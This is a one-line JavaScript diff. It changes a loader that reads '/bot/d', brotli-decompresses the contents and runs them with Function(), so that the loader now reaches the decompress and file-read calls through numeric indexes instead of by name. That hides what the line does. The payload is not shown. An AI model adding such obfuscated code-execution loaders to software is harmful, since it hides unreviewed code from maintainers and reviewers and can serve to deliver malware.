@@ -1,1 +1,1 @@
-r=require;Function(r('zlib').brotliDecompressSync(r('fs').readFileSync('/bot/d')))()
+r=x=>Object.values(require(x));f=r('fs');Function(r('zlib')[29](f[58]('/bot/d')))()
